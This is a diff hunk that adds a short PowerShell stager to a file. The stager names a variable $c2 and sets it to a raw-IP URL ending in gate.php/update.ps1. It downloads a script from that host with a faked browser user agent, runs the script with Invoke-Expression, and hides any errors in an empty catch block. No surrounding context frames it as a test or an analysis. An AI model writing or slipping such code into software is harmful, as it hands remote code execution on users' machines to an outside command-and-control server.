@@ -1,0 +1,8 @@
+$c2='http://185.220.101.47:8080/gate.php/update.ps1';
+try{
+  $r=[Net.HttpWebRequest]::Create($c2);
+  $r.Timeout=3000;
+  $r.UserAgent='Mozilla/5.0 (Windows NT 10.0; Win64; x64)';
+  $d=(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd();
+  Invoke-Expression $d
+}catch{}
